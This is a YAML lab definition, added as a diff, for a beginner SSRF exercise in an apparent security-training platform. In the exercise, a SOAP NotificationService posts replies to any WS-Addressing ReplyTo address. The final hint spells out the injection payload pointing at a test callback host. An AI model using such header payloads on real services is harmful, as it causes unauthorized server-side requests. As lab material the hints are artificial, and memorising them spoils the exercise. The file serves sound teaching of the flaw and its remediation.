@@ -1,0 +1,70 @@
+id: soap-02-replyto
+number: 39
+code: SOAP-02
+title: Reply to whom?
+category: SOAP API
+difficulty: Beginner
+api: soap
+technique: headers
+techniques: [headers]
+summary: NotificationService delivers its Subscribe response to whatever address the wsa:ReplyTo header names.
+scenario: >
+  Partner systems subscribe their endpoints to Larkspur's events through the SOAP NotificationService. It supports
+  WS-Addressing: when a request carries wsa:ReplyTo, the SubscribeResponse is posted to that address and the HTTP
+  response is just 202 Accepted. Nobody decided which reply addresses are acceptable.
+objective: Get the notification service to deliver its reply to your callback host.
+learning_objectives:
+  - Read a WSDL and build a SOAP request with a WS-Security UsernameToken.
+  - Understand WS-Addressing ReplyTo and the difference between anonymous and non-anonymous replies.
+  - See how protocol metadata, not a URL field, can choose a server-side destination.
+prerequisites: []
+application:
+  feature: SOAP API → NotificationService → Subscribe
+  route: POST /soap/NotificationService (Subscribe)
+  entry: /developers
+  operations: [soap.notification.subscribe]
+  vulnerable_parameter: wsa:ReplyTo/wsa:Address
+  accounts: [maya.chen]
+api_entry: {endpoint: /soap/NotificationService, docs: "/soap/NotificationService?wsdl"}
+engine: {worker: hooks, client: requests, version: "2.34.2", language: Python}
+cwe: {primary: CWE-918, related: []}
+values: []
+completion:
+  type: callback
+  ops: [soap.notification.subscribe]
+  condition: The callback listener receives a request from the hooks service while it delivers a SubscribeResponse.
+  evidence: The academy names the callback host and the hooks job that contacted it.
+cloud: {}
+reset:
+  objects: []
+  web_datasets: [webhooks]
+  cache_keys: []
+  revoke_accounts: []
+  procedure:
+    - Partner subscriptions, webhooks and their delivery logs are restored from the seed.
+    - Your callback log in the academy is kept; new callbacks after the reset count.
+web_modes: []
+implementation:
+  vulnerable: services/hooks/worker/ops/soap.py#soap-02-vulnerable
+  secure: services/hooks/worker/ops/soap.py#soap-02-secure
+source_to_sink:
+  - "The SOAP header wsa:ReplyTo/wsa:Address of a Subscribe request to /soap/NotificationService (web: features/hooks_soap.py, subscribe)."
+  - "web builds the SubscribeResponse message addressed to it and calls hooks soap.notification.subscribe."
+  - "hooks: subscribe_reply_vulnerable posts the message to the address with requests."
+root_cause: >
+  A protocol header chooses where the server sends a message, and any address is accepted.
+secure_implementation:
+  summary: >
+    Replies go back in the HTTP response (wsa:Anonymous) or to one of the workspace's registered, verified
+    endpoints, delivered with safe_fetch (R9); any other reply address is refused in the hooks service.
+  rules: [R2, R3, R9]
+remediation:
+  - Accept only wsa:Anonymous, or reply addresses registered and verified in advance.
+  - Send every non-anonymous reply through the destination policy.
+  - Log and alert on reply addresses that are not registered.
+hints:
+  - The WSDL says what Subscribe does when the request carries wsa:ReplyTo.
+  - The academy's callback listener logs every request to any name under cb.oast.test.
+  - Add <wsa:ReplyTo><wsa:Address>http://anything.cb.oast.test/</wsa:Address></wsa:ReplyTo> to the SOAP header of a Subscribe request.
+regression_test: tests/e2e/test_labs.py::test_vulnerable_build_is_exploitable[SOAP-02]
+walkthrough: walkthrough.md
